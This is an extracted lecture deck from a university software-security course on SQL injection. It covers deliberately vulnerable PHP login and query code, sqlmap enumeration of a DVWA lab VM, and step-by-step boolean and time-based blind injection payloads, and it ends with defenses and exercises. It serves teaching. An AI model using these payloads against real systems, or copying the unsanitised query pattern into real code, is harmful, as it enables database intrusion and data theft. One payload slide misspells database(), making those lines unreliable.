@@ -1,0 +1,1096 @@
+# 15：第十一章   WEB渗透实战基础.pdf
+共 55 页
+
+
+## 第 1 页
+软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期
+
+### 表格 1
+
+|  |
+|---|
+| 软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期 |
+
+## 第 2 页
+第十一章 WEB渗透实战基础
+q知识点一：SQL注入漏洞
+q知识点二：SQLMAP
+q知识点三：SQL盲注
+q知识点四：SQL注入的防御措施
+
+### 表格 1
+
+|  |
+|---|
+| 第十一章 WEB渗透实战基础
+q知识点一：SQL注入漏洞
+q知识点二：SQLMAP
+q知识点三：SQL盲注
+q知识点四：SQL注入的防御措施 |
+
+## 第 3 页
+3
+
+## 第 4 页
+4
+
+## 第 5 页
+知识点一
+SQL注入漏洞
+
+### 表格 1
+
+|  |
+|---|
+| 知识点一
+SQL注入漏洞 |
+
+## 第 6 页
+应用模式
+Web
+前后端不分离 前后端分离
+6
+https://www.cnblogs.com/xo1990/p/14661628.html
+
+### 表格 1
+
+|  |
+|---|
+| 应用模式
+Web
+前后端不分离 前后端分离
+6
+https://www.cnblogs.com/xo1990/p/14661628.html |
+
+## 第 7 页
+语法
+SQL
+SQL是用于访问和处理数据库的标准的计算机语言。SQL是二十世纪七十年代由IBM创建的，
+于1992年作为国际标准纳入ANSI。
+DDL用于定义数据库结构
+DML用于对数据库进行查询或更新
+7
+
+### 表格 1
+
+|  |
+|---|
+| 语法
+SQL
+SQL是用于访问和处理数据库的标准的计算机语言。SQL是二十世纪七十年代由IBM创建的，
+于1992年作为国际标准纳入ANSI。
+DDL用于定义数据库结构
+DML用于对数据库进行查询或更新
+7 |
+
+## 第 8 页
+的主要指令有
+DDL
+8
+
+### 表格 1
+
+|  |
+|---|
+| 的主要指令有
+DDL
+8 |
+
+## 第 9 页
+的主要指令有
+DML
+几个关键的SQL命令
+SELECT [column-names] FROM [table-name];
+[select-statement] UNION [select-statement];
+EXEC [sql-command-name][arguments to command]
+9
+
+### 表格 1
+
+|  |
+|---|
+| 的主要指令有
+DML
+几个关键的SQL命令
+SELECT [column-names] FROM [table-name];
+[select-statement] UNION [select-statement];
+EXEC [sql-command-name][arguments to command]
+9 |
+
+## 第 10 页
+需要使用一些特殊的字符来构建 语句
+SQL
+10
+
+### 表格 1
+
+|  |
+|---|
+| 需要使用一些特殊的字符来构建 语句
+SQL
+10 |
+
+## 第 11 页
+注入原理
+SQL注入是一种将SQL代码插入或添加到应用（用户）的输入参数中的攻击，之后再将这些参数传递给后台
+SQL服务器加以解析并执行。
+Web浏览器（表示层）向中间层（Web服务器）发送请求，中间层通过查询、更新数据库（存储层）来响应该请求。
+当用户通过Web表单提交数据时，如果输入框的值没有经过有效性检查，则这些数据将会作为SQL查询的一部分。
+11
+
+### 表格 1
+
+|  |
+|---|
+| 注入原理
+SQL注入是一种将SQL代码插入或添加到应用（用户）的输入参数中的攻击，之后再将这些参数传递给后台
+SQL服务器加以解析并执行。
+Web浏览器（表示层）向中间层（Web服务器）发送请求，中间层通过查询、更新数据库（存储层）来响应该请求。
+当用户通过Web表单提交数据时，如果输入框的值没有经过有效性检查，则这些数据将会作为SQL查询的一部分。
+11 |
+
+## 第 12 页
+例如
+如果一个网页的表单通过如下代码实现
+<form action=”xxx.php”method=”GET”>
+<input type=”text” name=”user”/>
+<input type=”text” name=”passwd”>
+<input type=”submit”/>
+</form>
+核心代码如下
+<?php
+/*…*/
+$sql="select * from table where user=$_GET[“user”] and password=$_GET[“passwd”]";
+$result=mysql_query($sql);//执行查询
+/*…*/
+?>
+12
+
+### 表格 1
+
+|  |
+|---|
+| 例如
+如果一个网页的表单通过如下代码实现
+<form action=”xxx.php”method=”GET”>
+<input type=”text” name=”user”/>
+<input type=”text” name=”passwd”>
+<input type=”submit”/>
+</form>
+核心代码如下
+<?php
+/*…*/
+$sql="select * from table where user=$_GET[“user”] and password=$_GET[“passwd”]";
+$result=mysql_query($sql);//执行查询
+/*…*/
+?>
+12 |
+
+## 第 13 页
+当用户通过浏览器向表单提交了用户名“bob”，密码“abc123”时，那
+么下面的HTTP查询将被发送给Web服务器：
+当Web服务器收到这个请求时，将构建并执行一条（发送给数据库服务器
+的）SQL查询。在这个示例中，该SQL请求如下所示：
+13
+
+### 表格 1
+
+|  |
+|---|
+| 当用户通过浏览器向表单提交了用户名“bob”，密码“abc123”时，那
+么下面的HTTP查询将被发送给Web服务器：
+当Web服务器收到这个请求时，将构建并执行一条（发送给数据库服务器
+的）SQL查询。在这个示例中，该SQL请求如下所示：
+13 |
+
+## 第 14 页
+这样，注释符--后面的内容将会被完全注释掉，也就是说，对于伪造bob的用户，并不需求提供正确的密码，就
+可以查询到bob的相关信息。
+14
+
+### 表格 1
+
+|  |
+|---|
+| 这样，注释符--后面的内容将会被完全注释掉，也就是说，对于伪造bob的用户，并不需求提供正确的密码，就
+可以查询到bob的相关信息。
+14 |
+
+## 第 15 页
+寻找注入点
+如果要对一个网站进行SQL注入攻击，首先需要找到存在SQL注入漏洞的地方，也就是注入点。可能的SQL注
+入点一般存在于登录页面、查找页面或添加页面等用户可以查找或修改数据的地方。
+我们以数字类型为例，进行以下的讲解。
+如果下面两个方法能成功，说明存在SQL注入漏洞，也就是他们对输入信息
+并没有做有效的筛查和处理。
+15
+
+### 表格 1
+
+|  |
+|---|
+| 寻找注入点
+如果要对一个网站进行SQL注入攻击，首先需要找到存在SQL注入漏洞的地方，也就是注入点。可能的SQL注
+入点一般存在于登录页面、查找页面或添加页面等用户可以查找或修改数据的地方。
+我们以数字类型为例，进行以下的讲解。
+如果下面两个方法能成功，说明存在SQL注入漏洞，也就是他们对输入信息
+并没有做有效的筛查和处理。
+15 |
+
+## 第 16 页
+一段有问题的代码
+<?php
+$con=mysql_connect("localhost","root","lenovo");
+if(!$con){ die(mysql_error()); }
+mysql_select_db("products",$con);
+$sql="select * from category where id=$_GET[id]";
+echo $sql."<br>";
+$result=mysql_query($sql,$con);
+while($row=mysql_fetch_array($result,MYSQL_NUM))
+{
+echo $row[0]." ".$row[1]." ".$row[2] ."<br>";
+}
+mysql_free_result($result);
+mysql_close($con);
+?>
+16
+
+### 表格 1
+
+|  |
+|---|
+| 一段有问题的代码
+<?php
+$con=mysql_connect("localhost","root","lenovo");
+if(!$con){ die(mysql_error()); }
+mysql_select_db("products",$con);
+$sql="select * from category where id=$_GET[id]";
+echo $sql."<br>";
+$result=mysql_query($sql,$con);
+while($row=mysql_fetch_array($result,MYSQL_NUM))
+{
+echo $row[0]." ".$row[1]." ".$row[2] ."<br>";
+}
+mysql_free_result($result);
+mysql_close($con);
+?>
+16 |
+
+## 第 17 页
+“单引号”法
+在URL参数后添加一个单引号，若存在注入点则通常会返回一个错误，例如，
+下列错误通常表明存在MySQL注入漏洞：
+17
+
+### 表格 1
+
+|  |
+|---|
+| “单引号”法
+在URL参数后添加一个单引号，若存在注入点则通常会返回一个错误，例如，
+下列错误通常表明存在MySQL注入漏洞：
+17 |
+
+## 第 18 页
+“永真永假”法
+“单引号”法很直接，也很简单，但是对SQL注入有一定了解的程序员在编写程序时，都会将单引号过滤
+掉。如果再使用单引号测试，就无法检测到注入点了。这时，就可以使用经典的“永真永假”法。
+18
+
+### 表格 1
+
+|  |
+|---|
+| “永真永假”法
+“单引号”法很直接，也很简单，但是对SQL注入有一定了解的程序员在编写程序时，都会将单引号过滤
+掉。如果再使用单引号测试，就无法检测到注入点了。这时，就可以使用经典的“永真永假”法。
+18 |
+
+## 第 19 页
+课堂练习 （单选题 分）
+1 - 1
+Ø 单引号法测试注入点的原理是？
+验证程序是否对输入进行了验证
+A
+检查SQL语法是否正确
+B
+验证HTTP的请求方式是否为GET
+C
+验证SQL逻辑是否正确
+D
+19
+
+### 表格 1
+
+|  |
+|---|
+| 课堂练习 （单选题 分）
+1 - 1
+Ø 单引号法测试注入点的原理是？
+验证程序是否对输入进行了验证
+A
+检查SQL语法是否正确
+B
+验证HTTP的请求方式是否为GET
+C
+验证SQL逻辑是否正确
+D
+19 |
+
+## 第 20 页
+知识点二
+SQLMAP
+
+### 表格 1
+
+|  |
+|---|
+| 知识点二
+SQLMAP |
+
+## 第 21 页
+SQLMap
+Sqlmap是一款开源的命令行自动化SQL注入工具，用Python开发而成，kali中系统已装有sqlmap；而如果在
+windows下使用，则需要安装Python环境。下面介绍Sqlmap最为常用的命令：
+21
+
+### 表格 1
+
+|  |
+|---|
+| SQLMap
+Sqlmap是一款开源的命令行自动化SQL注入工具，用Python开发而成，kali中系统已装有sqlmap；而如果在
+windows下使用，则需要安装Python环境。下面介绍Sqlmap最为常用的命令：
+21 |
+
+## 第 22 页
+SQLMap
+Sqlmap是一款开源的命令行自动化SQL注入工具，用Python开发而成，kali中系统已装有sqlmap；而如果在
+windows下使用，则需要安装Python环境。下面介绍Sqlmap最为常用的命令：
+22
+
+### 表格 1
+
+|  |
+|---|
+| SQLMap
+Sqlmap是一款开源的命令行自动化SQL注入工具，用Python开发而成，kali中系统已装有sqlmap；而如果在
+windows下使用，则需要安装Python环境。下面介绍Sqlmap最为常用的命令：
+22 |
+
+## 第 23 页
+具体实践
+开放式Web应用程序安全项目(Open Web Application Security Project, OWASP)是世界上最知名的Web安全
+与数据库安全研究组织，该组织分别在2007年、2010年和2013年统计过十大Web安全漏洞。我们基于OWASP发
+布的开源虚拟镜像“OWASP Broken Web Applications VM”来演示如何寻找SQL注入漏洞。
+23
+
+### 表格 1
+
+|  |
+|---|
+| 具体实践
+开放式Web应用程序安全项目(Open Web Application Security Project, OWASP)是世界上最知名的Web安全
+与数据库安全研究组织，该组织分别在2007年、2010年和2013年统计过十大Web安全漏洞。我们基于OWASP发
+布的开源虚拟镜像“OWASP Broken Web Applications VM”来演示如何寻找SQL注入漏洞。
+23 |
+
+## 第 24 页
+首先，在虚拟机加载该虚拟映像。启动该虚拟机后将显示其IP地址，在本机浏览器打开该地址即可访问，如
+下图所示，我们选择Damn Vulnerable Web Application，通过用户名user密码user登录，选择SQL
+Injection。同时，将网页左下端的DVWA Security设置为low。
+24
+
+### 表格 1
+
+|  |
+|---|
+| 首先，在虚拟机加载该虚拟映像。启动该虚拟机后将显示其IP地址，在本机浏览器打开该地址即可访问，如
+下图所示，我们选择Damn Vulnerable Web Application，通过用户名user密码user登录，选择SQL
+Injection。同时，将网页左下端的DVWA Security设置为low。
+24 |
+
+## 第 25 页
+接下来判断是否能够进行注入，通过“单引号”法进行测试，在提交栏里输入一个单引号，发现报错，错误
+信息为：You have an error in your SQL syntax; check the manual that corresponds to your MySQL
+server version for the right syntax to use near ''''' at line 1 ，初步认定可以注入。
+接下来，我们通过Sqlmap进行自动化注入。
+25
+
+### 表格 1
+
+|  |
+|---|
+| 接下来判断是否能够进行注入，通过“单引号”法进行测试，在提交栏里输入一个单引号，发现报错，错误
+信息为：You have an error in your SQL syntax; check the manual that corresponds to your MySQL
+server version for the right syntax to use near ''''' at line 1 ，初步认定可以注入。
+接下来，我们通过Sqlmap进行自动化注入。
+25 |
+
+## 第 26 页
+意味着，要能访问sqli页面，需要通过login.php优先登录，登录后才可以访问。因此，需要获取登录权限
+才可以。但假定我们难以猜测得到用户口令和密码，但我们可以想办法获取其cookie值，
+实现会话劫持。
+26
+
+### 表格 1
+
+|  |
+|---|
+| 意味着，要能访问sqli页面，需要通过login.php优先登录，登录后才可以访问。因此，需要获取登录权限
+才可以。但假定我们难以猜测得到用户口令和密码，但我们可以想办法获取其cookie值，
+实现会话劫持。
+26 |
+
+## 第 27 页
+打开本地代理服务器 ：
+Paros
+27
+
+### 表格 1
+
+|  |
+|---|
+| 打开本地代理服务器 ：
+Paros
+27 |
+
+## 第 28 页
+设置代理：
+28
+
+### 表格 1
+
+|  |
+|---|
+| 设置代理：
+28 |
+
+## 第 29 页
+在网页的输入框中，输入 ，选择提交后，
+123
+查看 拦截到的数据包信息。
+Paros
+29
+
+### 表格 1
+
+|  |
+|---|
+| 在网页的输入框中，输入 ，选择提交后，
+123
+查看 拦截到的数据包信息。
+Paros
+29 |
+
+## 第 30 页
+记录其 和 信息
+url cookie
+http://192.168.32.134/dvwa/vulnerabilities/sqli/?id=2&Submit=Submit
+判定注入
+30
+
+### 表格 1
+
+|  |
+|---|
+| 记录其 和 信息
+url cookie
+http://192.168.32.134/dvwa/vulnerabilities/sqli/?id=2&Submit=Submit
+判定注入
+30 |
+
+## 第 31 页
+列举数据库
+31
+
+### 表格 1
+
+|  |
+|---|
+| 列举数据库
+31 |
+
+## 第 32 页
+列举表
+列举列
+32
+
+### 表格 1
+
+|  |
+|---|
+| 列举表
+列举列
+32 |
+
+## 第 33 页
+课堂练习 （单选题 分）
+2 - 1
+Ø sqlmap -u url --tables -D “testdb”语句的作用是？
+检查url是否存在SQL注入点
+A
+通过SQL注入列举所有的数据库
+B
+通过SQL注入列举数据库testdb的所有表
+C
+通过SQL注入列举所有数据库和所有表
+D
+33
+
+### 表格 1
+
+|  |
+|---|
+| 课堂练习 （单选题 分）
+2 - 1
+Ø sqlmap -u url --tables -D “testdb”语句的作用是？
+检查url是否存在SQL注入点
+A
+通过SQL注入列举所有的数据库
+B
+通过SQL注入列举数据库testdb的所有表
+C
+通过SQL注入列举所有数据库和所有表
+D
+33 |
+
+## 第 34 页
+知识点三
+SQL盲注
+
+### 表格 1
+
+|  |
+|---|
+| 知识点三
+SQL盲注 |
+
+## 第 35 页
+盲注
+SQL
+上面的实验已经证明了SQL注入的危害性，通过工具SQLMap可以轻松的获取数据库的所有
+表、列和数据，读者可能也有疑惑，它是如何达到目的的呢？
+• 有一些SQL注入可以将SQL执行的结果回显，这种情况下，可以直接通过回显的结果来显
+示想要查询的各类信息。
+• 但是，实际情况中，具有回显的注入点非常罕见。在这种情况下就需要利用SQL盲注。
+SQL盲注是不能通过直接显示的途径来获取数据库数据的方法。在盲注中，
+攻击者根据其返回页面的不同来判断信息（可能是页面内容的不同，也可
+以是响应时间不同）。一般情况下，盲注可分为三类：基于布尔SQL盲注、
+基于时间的SQL盲注、基于报错的SQL盲注。
+35
+
+### 表格 1
+
+|  |
+|---|
+| 盲注
+SQL
+上面的实验已经证明了SQL注入的危害性，通过工具SQLMap可以轻松的获取数据库的所有
+表、列和数据，读者可能也有疑惑，它是如何达到目的的呢？
+• 有一些SQL注入可以将SQL执行的结果回显，这种情况下，可以直接通过回显的结果来显
+示想要查询的各类信息。
+• 但是，实际情况中，具有回显的注入点非常罕见。在这种情况下就需要利用SQL盲注。
+SQL盲注是不能通过直接显示的途径来获取数据库数据的方法。在盲注中，
+攻击者根据其返回页面的不同来判断信息（可能是页面内容的不同，也可
+以是响应时间不同）。一般情况下，盲注可分为三类：基于布尔SQL盲注、
+基于时间的SQL盲注、基于报错的SQL盲注。
+35 |
+
+## 第 36 页
+常用 函数
+SQL
+36
+
+### 表格 1
+
+|  |
+|---|
+| 常用 函数
+SQL
+36 |
+
+## 第 37 页
+基于布尔的 盲注
+SQL
+对于一个注入点，页面只返回True和False两种类型页面，此时可以利用基于布尔的盲注。布尔盲注就是通
+过判断语句来猜解，如果判断条件正确则页面显示正常，否则报错，这样一轮一轮猜下去直到猜对，是挺麻
+烦但是相对简单的盲注方式。
+37
+
+### 表格 1
+
+|  |
+|---|
+| 基于布尔的 盲注
+SQL
+对于一个注入点，页面只返回True和False两种类型页面，此时可以利用基于布尔的盲注。布尔盲注就是通
+过判断语句来猜解，如果判断条件正确则页面显示正常，否则报错，这样一轮一轮猜下去直到猜对，是挺麻
+烦但是相对简单的盲注方式。
+37 |
+
+## 第 38 页
+实验七： 中的 实践
+DVWA SQL Injection(Blind)
+接下来，通过DVWA中提供的注入案例，进行手工盲注，目标是推测出数据库、表和字段。手工盲注的过程，
+就像你与一个机器人聊天，这个机器人知道的很多，但只会回答“是”或者“不是”，因此你需要询问它这
+样的问题，例如“数据库名字的第一个字母是不是a？”，通过这种机械的询问，最终获得你想要的数据。
+第一步：判断是否存在注入，注入是字符型还是数字型
+输入1，显示相应用户存在：
+38
+
+### 表格 1
+
+|  |
+|---|
+| 实验七： 中的 实践
+DVWA SQL Injection(Blind)
+接下来，通过DVWA中提供的注入案例，进行手工盲注，目标是推测出数据库、表和字段。手工盲注的过程，
+就像你与一个机器人聊天，这个机器人知道的很多，但只会回答“是”或者“不是”，因此你需要询问它这
+样的问题，例如“数据库名字的第一个字母是不是a？”，通过这种机械的询问，最终获得你想要的数据。
+第一步：判断是否存在注入，注入是字符型还是数字型
+输入1，显示相应用户存在：
+38 |
+
+## 第 39 页
+输入1' and 1=1 #，单引号为了闭合原来SQL语句中的第一个单引号，而后面的#为了闭合后面的单引号。运
+行后，显示存在：
+输入1 and 1=1试试？好像也行，原因？
+Mysql对数值型字段输入的如果有非字符，
+有默认处理，只提取前面有效数字使用
+所以，也可以利用这一点来判断是否是数值
+型还是字符型的注入。
+输入1' and 1=2 #，显示不存在：
+说明存在字符型的SQL盲注。
+39
+
+### 表格 1
+
+|  |
+|---|
+| 输入1' and 1=1 #，单引号为了闭合原来SQL语句中的第一个单引号，而后面的#为了闭合后面的单引号。运
+行后，显示存在：
+输入1 and 1=1试试？好像也行，原因？
+Mysql对数值型字段输入的如果有非字符，
+有默认处理，只提取前面有效数字使用
+所以，也可以利用这一点来判断是否是数值
+型还是字符型的注入。
+输入1' and 1=2 #，显示不存在：
+说明存在字符型的SQL盲注。
+39 |
+
+## 第 40 页
+点页面右下角View Source，来查看源代码
+40
+
+### 表格 1
+
+|  |
+|---|
+| 点页面右下角View Source，来查看源代码
+40 |
+
+## 第 41 页
+第二步：猜解当前数据库名
+想要猜解数据库名，首先要猜解数据库名的长度，然后挨个猜解字符。
+输入1' and length(database())=1 #，显示不存在；
+输入1' and length(database())=2 #，显示不存在；
+输入1' and length(database())=3 #，显示不存在；
+输入1' and length(database())=4 #，显示存在：
+说明数据库名长度为4。
+41
+
+### 表格 1
+
+|  |
+|---|
+| 第二步：猜解当前数据库名
+想要猜解数据库名，首先要猜解数据库名的长度，然后挨个猜解字符。
+输入1' and length(database())=1 #，显示不存在；
+输入1' and length(database())=2 #，显示不存在；
+输入1' and length(database())=3 #，显示不存在；
+输入1' and length(database())=4 #，显示存在：
+说明数据库名长度为4。
+41 |
+
+## 第 42 页
+思考：如何获得数据库名字？一个个数据库名字尝试？何不采用二分法？
+输入1' and ascii(substr(databse(),1,1))>97 #，显示存在，说明数据库名的第一个字符的ascii值大于97
+（小写字母a的ascii值）；
+输入1' and ascii(substr(databse(),1,1))<122 #，显示存在，说明数据库名的第一个字符的ascii值小于
+122（小写字母z的ascii值）；
+输入1' and ascii(substr(databse(),1,1))<109 #，显示存在，说明数据库名的第一个字符的ascii值小于
+109（小写字母m的ascii值）；
+输入1' and ascii(substr(databse(),1,1))<103 #，显示存在，说明数据库名的第一个字符的ascii值小于
+103（小写字母g的ascii值）；
+输入1' and ascii(substr(databse(),1,1))<100 #，显示不存在，说明数据库名的第一个字符的ascii值不小
+于100（小写字母d的ascii值）；
+输入1' and ascii(substr(databse(),1,1))>100 #，显示不存在，说明数据库名的第一个字符的ascii值不大
+于100（小写字母d的ascii值），所以数据库名的第一个字符的ascii值为100，即小写字母d。
+…
+重复上述步骤，就可以猜解出完整的数据库名（dvwa）了。
+42
+
+### 表格 1
+
+|  |
+|---|
+| 思考：如何获得数据库名字？一个个数据库名字尝试？何不采用二分法？
+输入1' and ascii(substr(databse(),1,1))>97 #，显示存在，说明数据库名的第一个字符的ascii值大于97
+（小写字母a的ascii值）；
+输入1' and ascii(substr(databse(),1,1))<122 #，显示存在，说明数据库名的第一个字符的ascii值小于
+122（小写字母z的ascii值）；
+输入1' and ascii(substr(databse(),1,1))<109 #，显示存在，说明数据库名的第一个字符的ascii值小于
+109（小写字母m的ascii值）；
+输入1' and ascii(substr(databse(),1,1))<103 #，显示存在，说明数据库名的第一个字符的ascii值小于
+103（小写字母g的ascii值）；
+输入1' and ascii(substr(databse(),1,1))<100 #，显示不存在，说明数据库名的第一个字符的ascii值不小
+于100（小写字母d的ascii值）；
+输入1' and ascii(substr(databse(),1,1))>100 #，显示不存在，说明数据库名的第一个字符的ascii值不大
+于100（小写字母d的ascii值），所以数据库名的第一个字符的ascii值为100，即小写字母d。
+…
+重复上述步骤，就可以猜解出完整的数据库名（dvwa）了。
+42 |
+
+## 第 43 页
+第三步：猜解数据库中的表名
+首先猜解数据库中表的数量：
+1' and (select count (table_name) from information_schema.tables where
+table_schema=database())=1 # 显示不存在
+1' and (select count (table_name) from information_schema.tables where
+table_schema=database() )=2 # 显示存在
+说明数据库中共有两个表。
+43
+
+### 表格 1
+
+|  |
+|---|
+| 第三步：猜解数据库中的表名
+首先猜解数据库中表的数量：
+1' and (select count (table_name) from information_schema.tables where
+table_schema=database())=1 # 显示不存在
+1' and (select count (table_name) from information_schema.tables where
+table_schema=database() )=2 # 显示存在
+说明数据库中共有两个表。
+43 |
+
+## 第 44 页
+接着挨个猜解表名：
+1' and length(substr((select table_name from information_schema.tables
+where table_schema=database() limit 0,1),1))=1 # 显示不存在
+1' and length(substr((select table_name from information_schema.tables
+where table_schema=database() limit 0,1),1))=2 # 显示不存在
+…
+1' and length(substr((select table_name from information_schema.tables
+where table_schema=database() limit 0,1),1))=9 # 显示存在
+说明第一个表名长度为9。
+44
+
+### 表格 1
+
+|  |
+|---|
+| 接着挨个猜解表名：
+1' and length(substr((select table_name from information_schema.tables
+where table_schema=database() limit 0,1),1))=1 # 显示不存在
+1' and length(substr((select table_name from information_schema.tables
+where table_schema=database() limit 0,1),1))=2 # 显示不存在
+…
+1' and length(substr((select table_name from information_schema.tables
+where table_schema=database() limit 0,1),1))=9 # 显示存在
+说明第一个表名长度为9。
+44 |
+
+## 第 45 页
+接下来，继续用二分法来猜测表名。
+1' and ascii(substr((select table_name from information_schema.tables where
+table_schema=database() limit 0,1),1,1))>97 # 显示存在
+1' and ascii(substr((select table_name from information_schema.tables where
+table_schema=database() limit 0,1),1,1))<122 # 显示存在
+1' and ascii(substr((select table_name from information_schema.tables where
+table_schema=database() limit 0,1),1,1))<109 # 显示存在
+1' and ascii(substr((select table_name from information_schema.tables where
+table_schema=database() limit 0,1),1,1))<103 # 显示不存在
+1' and ascii(substr((select table_name from information_schema.tables where
+table_schema=database() limit 0,1),1,1))>103 # 显示不存在
+说明第一个表的名字的第一个字符为小写字母g。
+重复上述步骤，即可猜解出两个表名（guestbook、users）。
+45
+
+### 表格 1
+
+|  |
+|---|
+| 接下来，继续用二分法来猜测表名。
+1' and ascii(substr((select table_name from information_schema.tables where
+table_schema=database() limit 0,1),1,1))>97 # 显示存在
+1' and ascii(substr((select table_name from information_schema.tables where
+table_schema=database() limit 0,1),1,1))<122 # 显示存在
+1' and ascii(substr((select table_name from information_schema.tables where
+table_schema=database() limit 0,1),1,1))<109 # 显示存在
+1' and ascii(substr((select table_name from information_schema.tables where
+table_schema=database() limit 0,1),1,1))<103 # 显示不存在
+1' and ascii(substr((select table_name from information_schema.tables where
+table_schema=database() limit 0,1),1,1))>103 # 显示不存在
+说明第一个表的名字的第一个字符为小写字母g。
+重复上述步骤，即可猜解出两个表名（guestbook、users）。
+45 |
+
+## 第 46 页
+第四步：猜解表中的字段名
+首先猜解表中字段的数量：
+1’ and (select count(column_name) from information_schema.columns where
+table_name= ’users’)=1# 显示不存在
+…
+1’ and (select count(column_name) from information_schema.columns where
+table_name= ’users’)=8 # 显示存在
+说明users表有8个字段。
+46
+
+### 表格 1
+
+|  |
+|---|
+| 第四步：猜解表中的字段名
+首先猜解表中字段的数量：
+1’ and (select count(column_name) from information_schema.columns where
+table_name= ’users’)=1# 显示不存在
+…
+1’ and (select count(column_name) from information_schema.columns where
+table_name= ’users’)=8 # 显示存在
+说明users表有8个字段。
+46 |
+
+## 第 47 页
+接着挨个猜解字段名：
+1’ and length(substr((select column_name from information_schema.columns
+where table_name= ’users’ limit 0,1),1))=1 # 显示不存在
+…
+1’ and length(substr((select column_name from information_schema.columns
+where table_name= ’users’ limit 0,1),1))=7 # 显示存在
+说明users表的第一个字段为7个字符长度。采用二分法，即可猜解出所有字段名。
+第五步：猜解表中数据
+继续用二分法
+47
+
+### 表格 1
+
+|  |
+|---|
+| 接着挨个猜解字段名：
+1’ and length(substr((select column_name from information_schema.columns
+where table_name= ’users’ limit 0,1),1))=1 # 显示不存在
+…
+1’ and length(substr((select column_name from information_schema.columns
+where table_name= ’users’ limit 0,1),1))=7 # 显示存在
+说明users表的第一个字段为7个字符长度。采用二分法，即可猜解出所有字段名。
+第五步：猜解表中数据
+继续用二分法
+47 |
+
+## 第 48 页
+基于时间的 盲注
+SQL
+也可以使用基于时间的SQL盲注
+首先判断是否存在注入，注入是字符型还是数字型：
+输入1’and sleep(5) #，感觉到明显延迟
+输入1 and sleep(5) #，没有延迟
+说明存在字符型的基于时间的盲注。
+猜解当前数据库名字长度：
+1’ and if(length(database())=1,sleep(5),1) #没有延迟
+1’ and if(length(database())=4,sleep(5),1) # 明显延迟
+采用二分法猜解数据库名：
+1’ and if(ascii(substr(database(),1,1))>97,sleep(5),1)# 明显延迟
+以此类推，猜解表、字段和数据
+48
+
+### 表格 1
+
+|  |
+|---|
+| 基于时间的 盲注
+SQL
+也可以使用基于时间的SQL盲注
+首先判断是否存在注入，注入是字符型还是数字型：
+输入1’and sleep(5) #，感觉到明显延迟
+输入1 and sleep(5) #，没有延迟
+说明存在字符型的基于时间的盲注。
+猜解当前数据库名字长度：
+1’ and if(length(database())=1,sleep(5),1) #没有延迟
+1’ and if(length(database())=4,sleep(5),1) # 明显延迟
+采用二分法猜解数据库名：
+1’ and if(ascii(substr(database(),1,1))>97,sleep(5),1)# 明显延迟
+以此类推，猜解表、字段和数据
+48 |
+
+## 第 49 页
+课堂练习 （单选题 分）
+3 - 1
+Ø 进行SQL盲注的时候，如果执行1’ and
+if(length(database())=4,sleep(5),3) # 存在明显延迟，说明？
+数据库中字段个数为3
+A
+数据库中表的个数为5
+B
+当前数据库的名字长度为4
+C
+当前库中当前表的长度为4
+D
+49
+
+### 表格 1
+
+|  |
+|---|
+| 课堂练习 （单选题 分）
+3 - 1
+Ø 进行SQL盲注的时候，如果执行1’ and
+if(length(database())=4,sleep(5),3) # 存在明显延迟，说明？
+数据库中字段个数为3
+A
+数据库中表的个数为5
+B
+当前数据库的名字长度为4
+C
+当前库中当前表的长度为4
+D
+49 |
+
+## 第 50 页
+知识点四
+SQL注入的防御措施
+
+### 表格 1
+
+|  |
+|---|
+| 知识点四
+SQL注入的防御措施 |
+
+## 第 51 页
+防御措施
+由于越来越多的攻击利用了SQL注入技术，也随之产生了很多试图解决注入漏洞的方案。
+目前被提出的方案有：
+51
+
+### 表格 1
+
+|  |
+|---|
+| 防御措施
+由于越来越多的攻击利用了SQL注入技术，也随之产生了很多试图解决注入漏洞的方案。
+目前被提出的方案有：
+51 |
+
+## 第 52 页
+对提交数据的合法性进行检查
+1.
+方案1被公认是最根本的解决方案，在确认客户端的输入合法之前，服
+务端拒绝进行关键性的处理操作，不过这需要开发者能够以一种安全的
+方式来构建网络应用程序，虽然已有大量针对在网络应用程序开发中如
+何安全地访问数据库的文档出版，但仍然有很多开发者缺乏足够的安全
+意识，造成开发出的产品中依旧存在注入漏洞。
+封装客户端提交信息
+2.
+方案2的做法需要RDBMS的支持，目前只有Oracle采用该技术
+52
+
+### 表格 1
+
+|  |
+|---|
+| 对提交数据的合法性进行检查
+1.
+方案1被公认是最根本的解决方案，在确认客户端的输入合法之前，服
+务端拒绝进行关键性的处理操作，不过这需要开发者能够以一种安全的
+方式来构建网络应用程序，虽然已有大量针对在网络应用程序开发中如
+何安全地访问数据库的文档出版，但仍然有很多开发者缺乏足够的安全
+意识，造成开发出的产品中依旧存在注入漏洞。
+封装客户端提交信息
+2.
+方案2的做法需要RDBMS的支持，目前只有Oracle采用该技术
+52 |
+
+## 第 53 页
+替换或删除敏感字符 字符串
+3. /
+方案3则是一种不完全的解决措施，例如，当客户端的输入为
+“…ccmdmcmdd…”时，在对敏感字符串“cmd”替换删除以后，剩下的
+字符正好是“…cmd…”。
+屏蔽出错信息
+4.
+方案4是目前最常被采用的方法，很多安全文档都认为SQL注入攻击需要通过错误信息收集信息，有些甚至声
+称某些特殊的任务若缺乏详细的错误信息则不能完成，这使很多安全专家形成一种观念，即注入攻击在缺乏
+详细错误的情况下不能实施。而实际上，屏蔽错误信息是在服务端处理完毕之后进行补救，攻击其实已经发
+生，只是企图阻止攻击者知道攻击的结果而已。
+通常，上面这些方法需要结合使用
+53
+
+### 表格 1
+
+|  |
+|---|
+| 替换或删除敏感字符 字符串
+3. /
+方案3则是一种不完全的解决措施，例如，当客户端的输入为
+“…ccmdmcmdd…”时，在对敏感字符串“cmd”替换删除以后，剩下的
+字符正好是“…cmd…”。
+屏蔽出错信息
+4.
+方案4是目前最常被采用的方法，很多安全文档都认为SQL注入攻击需要通过错误信息收集信息，有些甚至声
+称某些特殊的任务若缺乏详细的错误信息则不能完成，这使很多安全专家形成一种观念，即注入攻击在缺乏
+详细错误的情况下不能实施。而实际上，屏蔽错误信息是在服务端处理完毕之后进行补救，攻击其实已经发
+生，只是企图阻止攻击者知道攻击的结果而已。
+通常，上面这些方法需要结合使用
+53 |
+
+## 第 54 页
+作业十二： 盲注（附件题 分）
+SQL - 100
+Ø 题目：基于DVWA里的SQL盲注案例，实施手工盲注，参考课本，撰写实验报告。
+Ø 提示：请使用“实验报告模板.docx”。
+Ø DDL：一周（下周二中午12:00:00）
+Ø 津南实验楼A区204
+54
+
+### 表格 1
+
+|  |
+|---|
+| 作业十二： 盲注（附件题 分）
+SQL - 100
